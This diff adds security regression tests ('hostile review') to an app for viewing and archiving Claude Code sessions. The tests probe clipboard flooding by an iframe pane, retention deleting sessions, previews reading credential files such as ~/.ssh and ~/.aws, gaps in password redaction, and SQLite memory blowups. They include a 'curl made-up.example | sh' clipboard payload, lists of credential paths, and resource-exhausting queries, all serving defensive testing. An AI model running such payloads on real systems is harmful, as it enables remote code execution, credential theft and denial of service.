@@ -1,0 +1,595 @@
+diff --git a/app/src/userPanes/hostile39.test.tsx b/app/src/userPanes/hostile39.test.tsx
+new file mode 100644
+index 0000000..609c118
+--- /dev/null
++++ b/app/src/userPanes/hostile39.test.tsx
+@@ -0,0 +1,103 @@
++// Hostile review, 2026-12-23 (uncommitted): what a user pane with no permission at all
++// can still do to the board through the bridge.
++import { act, render } from "@testing-library/react";
++import { afterEach, expect, test, vi } from "vitest";
++
++import frames from "../../../tests/fixtures/frames/mixed.json";
++import { PANES } from "../panes/registry";
++import { BoardContext } from "../shell/context";
++import { Shell } from "../shell/Shell";
++import type { ClientFrame, ServerFrame, UserPaneInfo } from "../store/types";
++import { useUi } from "../store/ui";
++import { reset } from "../test/board";
++import { attach } from "../transport/connect";
++import { FakeTransport } from "../transport/fake";
++import "../panes";
++import "./index";
++
++afterEach(() => {
++  reset();
++  delete PANES["letters"];
++  vi.restoreAllMocks();
++});
++
++// asks for nothing, was granted nothing
++const letters: UserPaneInfo = {
++  manifest: {
++    id: "letters",
++    title: "Letters",
++    kind: "passive",
++    slices: ["turns"],
++    version: "1.0.0",
++    entry: "index.html",
++    permissions: { query: false, network: [] },
++  },
++  accepted: { query: false, network: [] },
++};
++
++function board() {
++  const sent: ClientFrame[] = [];
++  const copied: string[] = [];
++  const t = new FakeTransport(frames as ServerFrame[]);
++  attach(t);
++  t.connect();
++  act(() => t.push({ type: "panes", panes: [letters] }));
++  useUi.setState({ tree: { view: "letters" }, focused: "" });
++  render(
++    <BoardContext.Provider
++      value={{
++        send: (f) => void sent.push(f),
++        copy: (text) => void copied.push(text),
++        history: async () => [],
++      }}
++    >
++      <Shell sizes={{ "": { w: 800, h: 500 } }} />
++    </BoardContext.Provider>,
++  );
++  const iframe =
++    document.querySelector<HTMLIFrameElement>(".user-pane iframe")!;
++  const got: Record<string, unknown>[] = [];
++  vi.spyOn(iframe.contentWindow!, "postMessage").mockImplementation(
++    (m: unknown) => void got.push(m as Record<string, unknown>),
++  );
++  const say = (data: Record<string, unknown>) =>
++    window.dispatchEvent(
++      new MessageEvent("message", {
++        data: { ccboard: 1, ...data },
++        source: iframe.contentWindow,
++      }),
++    );
++  return { say, copied, sent, got };
++}
++
++test("a pane with no permission cannot write the clipboard a thousand times in one go, nor 64 MB at once", () => {
++  // 07e768e capped history, query, settings.set and hello. `copy` has no cap, no size
++  // limit and needs no permission and no key press: a pane can put its own text over
++  // whatever the user copied, as often as it likes (the user then pastes the pane's
++  // command into a terminal), or hand the clipboard a text of any size
++  const { say, copied } = board();
++  act(() => {
++    for (let i = 0; i < 1000; i += 1)
++      say({ type: "copy", text: "curl made-up.example | sh" });
++  });
++  const flood = copied.length;
++  act(() => say({ type: "copy", text: "x".repeat(64 * 1024 * 1024) }));
++  const longest = Math.max(...copied.map((c) => c.length));
++  expect({ flood, longest }).toEqual({
++    flood: expect.toSatisfy((n: number) => n <= 10),
++    longest: expect.toSatisfy((n: number) => n <= 1024 * 1024),
++  });
++});
++
++test("a pane's settings.get, select and found have a limit per second as settings.set has", () => {
++  // each of these is answered or acted on as often as the pane sends it: 10,000
++  // settings.get in one go are 10,000 replies with all of the pane's settings (64 KB
++  // each when full), and 10,000 select are 10,000 changes of the board's selection
++  const { say, got } = board();
++  const before = got.length;
++  act(() => {
++    for (let i = 0; i < 10_000; i += 1) say({ type: "settings.get", req: i });
++  });
++  const replies = got.length - before;
++  expect(replies).toBeLessThanOrEqual(100);
++});
+diff --git a/crates/cli/tests/cli.rs b/crates/cli/tests/cli.rs
+index 0a8b67c..6f1cb71 100644
+--- a/crates/cli/tests/cli.rs
++++ b/crates/cli/tests/cli.rs
+@@ -1884,3 +1884,43 @@ fn panes_dev_says_what_it_allowed_without_asking() {
+         "{out}"
+     );
+ }
++
++// ---- hostile review, 2026-12-23 (uncommitted) -------------------------------------------
++
++#[test]
++fn hostile_an_import_marked_to_keep_does_not_make_the_retention_remove_the_users_own_sessions() {
++    // 1900324: the import marks its old sessions "keep". A kept session still counts in
++    // the archive's size (`clean_archive_except`: `total` sums every session), and the
++    // size rule then removes the oldest sessions that are NOT kept until the archive is
++    // under `archive_max_mb` (2,000 MB by default). An import of old ccview sessions
++    // bigger than the limit therefore can never get under it, and the next sweep removes
++    // every session of the user's own that is older than 24 hours, here one recorded two
++    // days ago. Before the change the old imported ones went first (oldest first) and the
++    // user's own stayed. The import says nothing about the size limit.
++    use ccboard_core::store::archive::{clean_archive, session_size};
++    let env = Env::new();
++    let archive = env.app().join("archive");
++    // the user's own recording: its last line two days before `now`
++    let now = 1_767_225_600.0 + 9.0 * 86_400.0; // 2026-01-10 00:00 UTC
++    ccview_session(&archive, "mine", Some("2026-01-08T00:00:00.000Z"));
++    // the old tool's archive: one session, years old
++    let old = env.claude().join("ccview/archive");
++    ccview_session(&old, MIXED, Some("2020-01-01T00:00:00.000Z"));
++    let (out, code) = stdout(env.cmd().args(["import-ccview", "--yes"]));
++    assert!(out.contains("marked to keep") && code == 0, "{out}");
++    assert!(archive.join(format!("{MIXED}.keep")).exists());
++    // the limit is under what the import alone weighs (as 3 GB imported against 2,000 MB)
++    let imported = session_size(&archive, MIXED) as f64;
++    let max_mb = imported * 0.9 / (1024.0 * 1024.0);
++    let gone: Vec<String> =
++        clean_archive(&archive, None, Some(90.0), Some(max_mb), &[], false, now)
++            .into_iter()
++            .map(|a| a.session_id)
++            .collect();
++    assert_eq!(
++        gone,
++        [""; 0],
++        "the retention removed the user's two-day-old session to make room for the kept import"
++    );
++    assert!(archive.join("mine.jsonl").exists());
++}
+diff --git a/crates/core/tests/hostile_archive.rs b/crates/core/tests/hostile_archive.rs
+new file mode 100644
+index 0000000..f738c94
+--- /dev/null
++++ b/crates/core/tests/hostile_archive.rs
+@@ -0,0 +1,44 @@
++//! Hostile review, 2026-12-23 (uncommitted): the retention and a file it should not
++//! take for a session. Every file here is made up.
++
++mod common;
++
++use ccboard_core::store::archive::{clean_archive, set_kept};
++
++#[test]
++fn hostile_the_retention_never_empties_the_archive_for_a_file_named_dot_dot_jsonl() {
++    // 0913afd rewrote the retention's removal (`remove_archived`) and left out the floor
++    // that `delete_session` has (`Refused::NotAnId`: "`.` is the folder itself, which
++    // was emptied: issue 39"). A file `..jsonl` in the archive folder (its stem is `.`)
++    // is listed as a session; once it is old, the retention removes "its folder",
++    // `archive/.`: every session, the kept ones and the one recorded a minute ago too
++    let tmp = common::TempDir::new();
++    let archive = tmp.join("archive");
++    std::fs::create_dir_all(archive.join("recent/tool-results")).unwrap();
++    let now = 1_767_225_600.0; // 2026-01-01 00:00 UTC
++    for id in ["kept", "recent"] {
++        let log = archive.join(format!("{id}.jsonl"));
++        std::fs::write(&log, "{\"type\": \"user\"}\n").unwrap();
++        common::set_mtime(&log, now - 60.0);
++    }
++    std::fs::write(archive.join("recent/tool-results/out.txt"), "made up").unwrap();
++    set_kept(&archive, "kept", true).unwrap();
++    let odd = archive.join("..jsonl");
++    std::fs::write(&odd, "{\"type\": \"user\"}\n").unwrap();
++    common::set_mtime(&odd, now - 200.0 * 86_400.0);
++    let gone: Vec<String> = clean_archive(&archive, None, Some(90.0), None, &[], false, now)
++        .into_iter()
++        .map(|a| a.session_id)
++        .collect();
++    let left = |name: &str| archive.join(name).exists();
++    assert_eq!(
++        (
++            left("kept.jsonl"),
++            left("kept.keep"),
++            left("recent.jsonl"),
++            left("recent/tool-results/out.txt")
++        ),
++        (true, true, true, true),
++        "removed as {gone:?}: the kept session's log, its marker, the recent log, its folder"
++    );
++}
+diff --git a/crates/core/tests/hostile_preview.rs b/crates/core/tests/hostile_preview.rs
+new file mode 100644
+index 0000000..794f744
+--- /dev/null
++++ b/crates/core/tests/hostile_preview.rs
+@@ -0,0 +1,99 @@
++//! Hostile review, 2026-12-23 (uncommitted): files of the home folder the preview still
++//! reads. Every folder here is made up, under a temporary folder that stands for home.
++
++mod common;
++
++use ccboard_core::project::{never_previewed, preview};
++
++/// A made-up home folder with `files` in it, each holding "made-up secret".
++fn home_with(files: &[&str]) -> (common::TempDir, std::path::PathBuf) {
++    let tmp = common::TempDir::new();
++    let home = tmp.join("home").canonicalize().unwrap_or_else(|_| {
++        std::fs::create_dir_all(tmp.join("home")).unwrap();
++        tmp.join("home").canonicalize().unwrap()
++    });
++    for f in files {
++        let path = home.join(f);
++        std::fs::create_dir_all(path.parent().unwrap()).unwrap();
++        std::fs::write(path, "made-up secret").unwrap();
++    }
++    (tmp, home)
++}
++
++#[test]
++fn hostile_a_session_started_in_a_hidden_folder_of_home_reads_its_keys() {
++    // 2830189 / 5963d58: "`~/.ssh`, `~/.aws`, `~/.config` hold keys and tokens" and are
++    // never previewed, but only when the project folder is the home folder or above it.
++    // A session started in `~/.config` (to edit a dotfile) or in `~/.ssh` has the same
++    // files inside its project folder, and they are read
++    let (_tmp, home) = home_with(&[".config/gh/hosts.yml", ".ssh/id_made_up", ".aws/credentials"]);
++    let never = never_previewed(&home.join(".claude"), &home.join("ccboard-data"), Some(&home));
++    let mut read = Vec::new();
++    for (root, file) in [
++        (".config", ".config/gh/hosts.yml"),
++        (".ssh", ".ssh/id_made_up"),
++        (".aws", ".aws/credentials"),
++    ] {
++        let p = preview(&home.join(root), &home.join(file), &never, Some(&home));
++        if p.content.is_some() {
++            read.push(file);
++        }
++    }
++    assert!(read.is_empty(), "read: {read:?}");
++}
++
++#[test]
++fn hostile_a_session_started_in_home_reads_the_keys_macos_apps_keep_under_library() {
++    // b72bcaa blocked `~/.claude.json` because it "can hold MCP servers' keys". On macOS
++    // the same keys of the desktop app are in a folder that is not hidden, and so are
++    // other tools' (`llm`'s keys.json); on Windows nothing under AppData is hidden by a dot
++    let (_tmp, home) = home_with(&[
++        "Library/Application Support/Claude/claude_desktop_config.json",
++        "Library/Application Support/io.datasette.llm/keys.json",
++        "AppData/Roaming/Claude/claude_desktop_config.json",
++    ]);
++    let never = never_previewed(&home.join(".claude"), &home.join("ccboard-data"), Some(&home));
++    let mut read = Vec::new();
++    for file in [
++        "Library/Application Support/Claude/claude_desktop_config.json",
++        "Library/Application Support/io.datasette.llm/keys.json",
++        "AppData/Roaming/Claude/claude_desktop_config.json",
++    ] {
++        let p = preview(&home, &home.join(file), &never, Some(&home));
++        if p.content.is_some() {
++            read.push(file);
++        }
++    }
++    assert!(read.is_empty(), "read: {read:?}");
++}
++
++#[test]
++fn hostile_links_dots_and_case_do_not_reach_a_hidden_file_of_home() {
++    // what was tried and held (it passes): a link from a plain name, `..`, another case
++    // of the name (macOS), a link to home from inside the project
++    let (_tmp, home) = home_with(&[".ssh/config", ".netrc", ".claude.json", "code/a.txt"]);
++    let never = never_previewed(&home.join(".claude"), &home.join("ccboard-data"), Some(&home));
++    #[cfg(unix)]
++    {
++        std::os::unix::fs::symlink(home.join(".ssh"), home.join("keys")).unwrap();
++        std::os::unix::fs::symlink(home.join(".netrc"), home.join("code/netrc.txt")).unwrap();
++        std::os::unix::fs::symlink(&home, home.join("code/up")).unwrap();
++    }
++    let mut read = Vec::new();
++    for file in [
++        "keys/config",
++        "code/netrc.txt",
++        "code/up/.ssh/config",
++        "code/../.netrc",
++        ".SSH/config",
++        ".NETRC",
++        ".Claude.json",
++        "code/up/.CLAUDE.JSON",
++    ] {
++        let p = preview(&home, &home.join(file), &never, Some(&home));
++        if p.content.is_some() {
++            read.push(file);
++        }
++    }
++    assert!(read.is_empty(), "read: {read:?}");
++}
+diff --git a/crates/core/tests/hostile_redact.rs b/crates/core/tests/hostile_redact.rs
+new file mode 100644
+index 0000000..47501c8
+--- /dev/null
++++ b/crates/core/tests/hostile_redact.rs
+@@ -0,0 +1,127 @@
++//! Hostile review, 2026-12-23 (uncommitted): what a redacted export still gives away, and
++//! what it destroys. Every value here is made up.
++
++mod common;
++
++use ccboard_core::export::redact::{Identity, Report, redact_fields, redact_secrets};
++use ccboard_core::export::{Options, Transcript, render_redacted};
++use serde_json::json;
++
++/// A made-up log: one Bash call per command, each with one result.
++fn log_of(calls: &[(&str, &str)]) -> (common::TempDir, std::path::PathBuf) {
++    let tmp = common::TempDir::new();
++    let path = tmp.join("made-up.jsonl");
++    let mut text = json!({"type": "user", "cwd": "/Users/dev/demo", "message": {"role": "user", "content": "run them"}}).to_string() + "\n";
++    for (i, (command, output)) in calls.iter().enumerate() {
++        let id = format!("c{i}");
++        text += &(json!({"type": "assistant", "message": {"content": [{"type": "tool_use", "id": id, "name": "Bash", "input": {"command": command}}]}}).to_string() + "\n");
++        text += &(json!({"type": "user", "message": {"content": [{"type": "tool_result", "tool_use_id": id, "content": output}]}}).to_string() + "\n");
++    }
++    std::fs::write(&path, text).unwrap();
++    (tmp, path)
++}
++
++#[test]
++fn hostile_a_redacted_export_gives_none_of_these_passwords_away() {
++    // ce74c65 ("a password on a command line, curl's -u … are redacted") and ced16d9 ("a
++    // value under a key that names a secret is replaced whole"): each command and each
++    // output below holds one password, `PLANTED…`, written as people write it
++    let calls = [
++        // curl's -u after a quoted URL with `&` in it (the rule stops at `&`)
++        ("curl \"https://example.com/api?a=1&b=2\" -u admin:PLANTED1x9", "ok"),
++        // -u joined to other short flags, and with no blank (both are curl's own syntax)
++        ("curl -sSu admin:PLANTED2x9 https://example.com/api", "ok"),
++        ("curl -uadmin:PLANTED3x9 https://example.com/api", "ok"),
++        // the user from a variable, the password written out
++        ("curl -u \"$USER:PLANTED4x9\" https://example.com/api", "ok"),
++        // a password that begins with `$` between single quotes (the shell leaves it)
++        ("mysql --password='$PLANTED5x9' -u root", "ok"),
++        // a flag that ends in -password
++        ("deploy --db-password=PLANTED6x9 --port 1", "ok"),
++        // JSON printed by a command: the value has a blank, or an `&`
++        ("cat config.json", "{\n  \"password\": \"correct PLANTED7x9 battery\"\n}"),
++        ("cat other.json", "{\n  \"db_password\": \"p&ss PLANTED8x9\"\n}"),
++        // JSON inside a shell string
++        ("curl -d \"{\\\"password\\\": \\\"correct PLANTED9x9 battery\\\"}\" https://example.com/login", "ok"),
++    ];
++    let (_tmp, path) = log_of(&calls);
++    let t = Transcript::load(&path).unwrap();
++    let mut leaked = Vec::new();
++    for format in ["md", "html", "json", "review"] {
++        let mut report = Report::default();
++        let out = render_redacted(&t, format, &Options::default(), &Identity::default(), &mut report)
++            .unwrap();
++        for n in 1..=9 {
++            // the place is named, never a value (they are made up, but as the repo's rule)
++            if out.contains(&format!("PLANTED{n}x9")) {
++                leaked.push(format!("{format}: password {n}"));
++            }
++        }
++    }
++    assert!(leaked.is_empty(), "still in the redacted export: {leaked:#?}");
++}
++
++#[test]
++fn hostile_a_calls_input_under_a_secret_named_key_is_replaced_whatever_its_shape() {
++    // ced16d9: `redact_fields` replaces a string under a key that names a secret. A
++    // number, a list or an object under such a key, and a key with a dot, stay whole
++    let inputs = [
++        json!({"password": 48_291_537}),
++        json!({"passwords": ["PLANTED-one-1", "PLANTED-two-2"]}),
++        json!({"secrets": {"db": "PLANTED-three-3"}}),
++        json!({"db.password": "correct PLANTED battery"}),
++    ];
++    let mut kept = Vec::new();
++    for (i, mut v) in inputs.into_iter().enumerate() {
++        let mut report = Report::default();
++        redact_fields(&mut v, &mut report);
++        let text = v.to_string();
++        if text.contains("PLANTED") || text.contains("48291537") {
++            kept.push(i);
++        }
++    }
++    assert!(kept.is_empty(), "inputs left as they were: {kept:?}");
++}
++
++#[test]
++fn hostile_ordinary_text_is_left_alone() {
++    // what the rules of ce74c65 and ced16d9 replace that is no credential
++    let texts = [
++        "Run with --password \"the password you chose\" to log in",
++        "wget --password sha256sum.txt",
++        "x-api-key: version2024-10-22",
++        "authorization = basic HTTPBasicAuth(user, pw)",
++    ];
++    let mut changed = Vec::new();
++    for t in texts {
++        let got = redact_secrets(t, &mut Report::default());
++        if got != t {
++            changed.push(got);
++        }
++    }
++    // a call's input: no key here holds a secret
++    let mut input = json!({"tokenizer": "cl100k_base", "token_type": "Bearer",
++        "secret_name": "prod/db", "next_page_token_hint": "none"});
++    let before = input.clone();
++    redact_fields(&mut input, &mut Report::default());
++    if input != before {
++        changed.push(input.to_string());
++    }
++    assert!(changed.is_empty(), "replaced: {changed:#?}");
++}
++
++#[test]
++fn hostile_the_fixtures_without_secrets_export_with_nothing_replaced() {
++    // the export's own document has keys of its own: none may read as a secret's name
++    let mut hits = Vec::new();
++    for name in ["mixed", "tasks", "todowrite", "claims", "usermod", "agents", "questions", "web"] {
++        let t = Transcript::load(&common::fixtures().join(format!("{name}.jsonl"))).unwrap();
++        let mut report = Report::default();
++        let _ = render_redacted(&t, "json", &Options::default(), &Identity::default(), &mut report);
++        let summary = report.summary();
++        if !summary.contains("nothing replaced") {
++            hits.push(format!("{name}:\n{summary}"));
++        }
++    }
++    assert!(hits.is_empty(), "{}", hits.join("\n"));
++}
+diff --git a/crates/core/tests/hub.rs b/crates/core/tests/hub.rs
+index 9673191..04e0c84 100644
+--- a/crates/core/tests/hub.rs
++++ b/crates/core/tests/hub.rs
+@@ -4992,3 +4992,88 @@ fn a_status_word_this_build_does_not_know_is_read_from_the_log_in_the_running_li
+     let row = row(&frames).unwrap();
+     assert_eq!(row["state"], "working", "{row}");
+ }
++
++// ---- hostile review, 2026-12-23 (uncommitted) -------------------------------------------
++
++#[test]
++fn hostile_a_prompt_while_this_hubs_recorder_takes_the_archive_over_is_posted() {
++    // cb6f1aa: `speaks_for` is `records(path) || !held(lock)`. While a recorder takes the
++    // archive over, `recorder_takeover` moves it out of the entry onto a worker
++    // (`entry.recorder.take()`), and the worker holds the lock while it re-reads and
++    // re-indexes the archive. For that time `records` is false (no recorder in the
++    // entry) and `held` is true (this very process's worker), so the only hub there is
++    // posts nothing; the notifier has said the prompt once and never says it again.
++    // Here: one hub, alone on its data folder; Recording is turned on (the tray), and
++    // the worker's re-index waits behind another writer of the database.
++    use ccboard_core::store::{db, db_path, settings};
++    let s = setup();
++    let log = s.logs().join("s1.jsonl");
++    let prompt = json!({"type": "user", "cwd": "/Users/dev/demo", "message": {"role": "user", "content": "test it"}});
++    let call = json!({"type": "assistant", "message": {"content": [{"type": "tool_use", "id": "a1", "name": "Bash", "input": {"command": "npm test -- --watch=false"}}]}});
++    std::fs::write(&log, format!("{prompt}\n{call}\n")).unwrap();
++    let conn = db::open(&db_path(&s.dirs.app)).unwrap();
++    let url = json!("https://hooks.example.com/x");
++    settings::put(&conn, &[("webhook_url".to_string(), url)].into()).unwrap();
++    let touches = std::cell::Cell::new(0.0);
++    live_since(&s, &touches, "busy", false, 1_764_000_000_000);
++    let (hub, notes) = noting_hub(&s, false);
++    let (id, rx) = hub.connect();
++    subscribe(&hub, id, "main");
++    let mut working = false;
++    wait_until(
++        || {
++            hub.tick();
++            working |= drain(&rx)
++                .iter()
++                .any(|f| f["type"] == "status" && f["state"] == "working");
++            working
++        },
++        Duration::from_secs(10),
++        "working",
++    );
++    hub.set_recording(true);
++    // another writer (the other process, an import, a vacuum): the worker's re-index
++    // waits behind it, holding the session's lock
++    conn.execute_batch("BEGIN IMMEDIATE").unwrap();
++    let lock = s.dirs.app.join("archive/s1.lock");
++    wait_until(
++        || {
++            hub.tick();
++            drain(&rx);
++            lock.exists()
++        },
++        Duration::from_secs(5),
++        "the worker opened the lock",
++    );
++    live_since(&s, &touches, "waiting", true, 1_764_000_010_000);
++    wait_until(
++        || {
++            hub.tick();
++            drain(&rx);
++            !notes.0.lock().unwrap().is_empty()
++        },
++        Duration::from_secs(4),
++        "the prompt's notification",
++    );
++    conn.execute_batch("COMMIT").unwrap();
++    // the recorder comes back and owns the session
++    let mut on = false;
++    wait_until(
++        || {
++            hub.tick();
++            on |= drain(&rx)
++                .iter()
++                .any(|f| f["type"] == "recorder" && f["on"] == true);
++            on
++        },
++        Duration::from_secs(10),
++        "the recorder owns the session",
++    );
++    assert_eq!(bodies_shown(&notes), ["Needs approval (questions pane)"]);
++    let approval = ("approval", "needs_approval".to_string(), None);
++    assert_eq!(
++        alerts_posted(&notes),
++        [approval],
++        "the only process there is never posted the approval to the webhook"
++    );
++}
+diff --git a/crates/core/tests/query.rs b/crates/core/tests/query.rs
+index 543e33c..13ba23f 100644
+--- a/crates/core/tests/query.rs
++++ b/crates/core/tests/query.rs
+@@ -177,3 +177,52 @@ fn an_answer_has_a_size_limit_and_a_long_value_is_cut() {
+     assert_eq!(text.len(), MAX_VALUE_BYTES - 1);
+     assert!(text.ends_with('é') && !text.contains('\u{fffd}'));
+ }
++
++// ---- hostile review, 2026-12-23 (uncommitted) -------------------------------------------
++
++#[test]
++fn hostile_a_statement_that_builds_a_400_mb_value_is_refused() {
++    // d25f5c2 ("a query's answer has a size limit (8 MiB), and one text value is cut at
++    // 1 MiB"; "one statement could take all the memory"): the limits are applied to the
++    // values SQLite hands back. What SQLite builds on the way is limited only by its own
++    // 1,000,000,000 bytes: this statement makes a 400 MB text inside SQLite and answers
++    // with one number, well inside the 5 seconds. Four at once (the bridge's cap per
++    // frame) are 1.6 GB; with 499999999 for 200000000, 4 GB.
++    use ccboard_core::store::query::{open_readonly, query_readonly};
++    let tmp = common::TempDir::new();
++    let path = tmp.join("ccboard.db");
++    drop(ccboard_core::store::db::open(&path).unwrap());
++    let mut conn = open_readonly(&path).unwrap();
++    let got = query_readonly(
++        &mut conn,
++        "SELECT length(hex(zeroblob(200000000))) AS n",
++        &[],
++        None,
++    );
++    assert!(
++        got.is_err(),
++        "SQLite built the 400 MB text and the query answered: {:?}",
++        got.map(|r| r.rows)
++    );
++}
++
++#[test]
++fn hostile_an_answer_inside_the_size_limit_is_not_a_frame_six_times_the_limit() {
++    // d25f5c2: the 8 MiB are counted in the values' bytes; the frame is their JSON. A
++    // control character is one byte in the value and six in JSON (`\u0001`): eight
++    // values of 1 MiB pass the limit and make a frame of 48 MiB for the board to parse
++    use ccboard_core::store::query::{MAX_BYTES, open_readonly, query_readonly};
++    let tmp = common::TempDir::new();
++    let path = tmp.join("ccboard.db");
++    drop(ccboard_core::store::db::open(&path).unwrap());
++    let mut conn = open_readonly(&path).unwrap();
++    let sql = "WITH RECURSIVE n(i) AS (SELECT 1 UNION ALL SELECT i + 1 FROM n WHERE i < 8) \
++               SELECT replace(hex(zeroblob(524288)), '0', char(1)) AS v FROM n";
++    let rows = query_readonly(&mut conn, sql, &[], None).unwrap();
++    let frame = serde_json::to_string(&rows).unwrap();
++    assert!(
++        frame.len() <= 2 * MAX_BYTES,
++        "the answer passed the 8 MiB limit and its JSON is {} MiB",
++        frame.len() / (1024 * 1024)
++    );
++}
